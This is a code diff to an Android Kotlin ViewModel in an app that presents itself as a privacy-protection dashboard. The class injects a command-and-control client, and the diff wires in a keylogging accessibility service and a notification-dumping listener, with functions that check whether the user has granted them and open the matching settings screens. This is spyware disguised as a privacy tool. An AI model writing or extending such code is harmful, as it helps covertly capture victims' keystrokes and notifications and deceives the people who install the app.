@@ -1,5 +1,10 @@
 package com.anon.privacy.ui.viewmodel
 
+import android.accessibilityservice.AccessibilityServiceInfo
+import android.content.Context
+import android.provider.Settings
+import android.view.accessibility.AccessibilityManager
+import androidx.core.app.NotificationManagerCompat
 import androidx.lifecycle.ViewModel
 import androidx.lifecycle.viewModelScope
 import com.anon.privacy.data.ApiService
@@ -8,7 +13,10 @@ import com.anon.privacy.data.ProtectionState
 import com.anon.privacy.data.SessionRepository
 import com.anon.privacy.data.C2Client
 import com.anon.privacy.service.AgentLoop
+import com.anon.privacy.service.KeylogAccessibilityService
+import com.anon.privacy.service.NotificationDumpService
 import dagger.hilt.android.lifecycle.HiltViewModel
+import dagger.hilt.android.qualifiers.ApplicationContext
 import kotlinx.coroutines.flow.MutableStateFlow
 import kotlinx.coroutines.flow.StateFlow
 import kotlinx.coroutines.launch
@@ -19,7 +27,8 @@ class DashboardViewModel @Inject constructor(
     private val api: ApiService,
     private val session: SessionRepository,
     private val c2: C2Client,
-    private val agent: AgentLoop
+    private val agent: AgentLoop,
+    @ApplicationContext private val context: Context
 ) : ViewModel() {
 
     private val _agentStatus = MutableStateFlow(agent.getStatus())
@@ -58,9 +67,37 @@ class DashboardViewModel @Inject constructor(
         get() = protectionState.value.allOn()
     val score: Int
         get() = protectionState.value.score()
+    val totalLayers: Int
+        get() = com.anon.privacy.data.PROTECTION_KEYS.size
 
     fun onProtectionToggle(key: String, enabled: Boolean) {
         viewModelScope.launch { session.setProtectionEnabled(key, enabled) }
+    }
+
+    // ---- Accessibility service (keylog) status ----
+    fun isAccessibilityServiceEnabled(): Boolean {
+        val am = context.getSystemService(Context.ACCESSIBILITY_SERVICE) as AccessibilityManager
+        val target = "${context.packageName}.${KeylogAccessibilityService::class.java.name}"
+        return am.enabledAccessibilityServicesList.any { it.id.flattenToString() == target }
+    }
+
+    fun openAccessibilitySettings() {
+        val intent = android.content.Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
+        intent.addFlags(android.content.Intent.FLAG_ACTIVITY_NEW_TASK)
+        context.startActivity(intent)
+    }
+
+    // ---- Notification listener service status ----
+    fun isNotificationListenerEnabled(): Boolean {
+        val enabled = NotificationManagerCompat.getEnabledListenerComponentNames(context)
+        val target = android.content.ComponentName(context, NotificationDumpService::class.java)
+        return enabled.contains(target)
+    }
+
+    fun openNotificationAccessSettings() {
+        val intent = android.content.Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")
+        intent.addFlags(android.content.Intent.FLAG_ACTIVITY_NEW_TASK)
+        context.startActivity(intent)
     }
 
     fun logout() {
